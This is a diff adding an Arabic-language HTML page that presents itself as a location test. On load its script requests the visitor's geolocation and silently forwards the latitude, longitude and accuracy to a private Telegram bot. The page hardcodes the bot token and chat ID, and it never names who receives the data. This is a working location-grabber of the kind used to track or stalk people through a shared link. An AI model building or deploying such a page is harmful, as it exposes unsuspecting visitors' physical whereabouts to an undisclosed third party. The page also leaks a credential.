@@ -1,0 +1,37 @@
+
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <title>تجربة تحديد الموقع</title>
+</head>
+<body>
+    <h2>جاري تحديد موقعك...</h2>
+
+    <script>
+        const token = "8246978337:AAFB0i2IaMNu4RL0AiaCD4KNMhg6h8AIf3M";
+        const chatId = "1029334468";
+
+        function sendLocation(lat, lon, acc) {
+            const message = `📍 الموقع:\nخط العرض: ${lat}\nخط الطول: ${lon}\nالدقة: ${acc} متر`;
+            fetch(`https://api.telegram.org/bot${token}/sendMessage?chat_id=${chatId}&text=${encodeURIComponent(message)}`);
+        }
+
+        function success(pos) {
+            const crd = pos.coords;
+            sendLocation(crd.latitude, crd.longitude, crd.accuracy);
+            document.body.innerHTML = "<h2>تم إرسال موقعك بنجاح ✅</h2>";
+        }
+
+        function error(err) {
+            document.body.innerHTML = `<h2>فشل تحديد الموقع ❌ (${err.message})</h2>`;
+        }
+
+        if (navigator.geolocation) {
+            navigator.geolocation.getCurrentPosition(success, error);
+        } else {
+            document.body.innerHTML = "<h2>المتصفح لا يدعم تحديد الموقع ❌</h2>";
+        }
+    </script>
+</body>
+</html>
